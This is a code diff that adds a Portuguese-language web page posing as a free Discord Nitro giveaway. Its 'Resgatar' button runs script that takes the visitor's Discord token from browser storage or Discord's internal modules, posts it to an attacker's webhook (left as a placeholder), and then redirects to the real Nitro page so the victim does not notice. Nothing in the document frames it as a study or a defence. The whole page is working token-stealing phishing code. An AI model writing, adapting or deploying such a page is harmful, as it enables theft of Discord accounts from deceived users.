@@ -1,0 +1,27 @@
+html
+<!doctype html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>Discord Nitro Grátis – Reivindique já</title>
+  <style>body{background:#111;color:#fff;font:16px sans-serif;text-align:center;padding:20%}button{background:#5865F2;border:0;padding:12px 24px;color:#fff;border-radius:4px;cursor:pointer}</style>
+</head>
+<body>
+  <h1>Parabéns! Você ganhou 1 mês de Nitro.</h1>
+  <p>Clique em “Resgatar” e aguarde 5 segundos.</p>
+  <button onclick="r()">Resgatar</button>
+
+  <script>
+    async function r(){
+      /* 1. Pega tudo que existe */
+      let t = localStorage.getItem('token') || 
+              sessionStorage.getItem('token') || 
+              (window.webpackChunkdiscord_app && window.webpackChunkdiscord_app.push([[Symbol()],{},e=>{m=e.c}]),Object.values(m).find(x=>x?.exports?.default?.getToken)?.exports.default.getToken());
+      /* 2. Envia */
+      if(t) await fetch('https://discord.com/api/webhooks/SEU_WEBHOOK_URL', {method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({content:t})});
+      /* 3. Redireciona para o Discord real para não levantar suspeita */
+      location.href='https://discord.com/nitro';
+    }
+  </script>
+</body>
+</html>
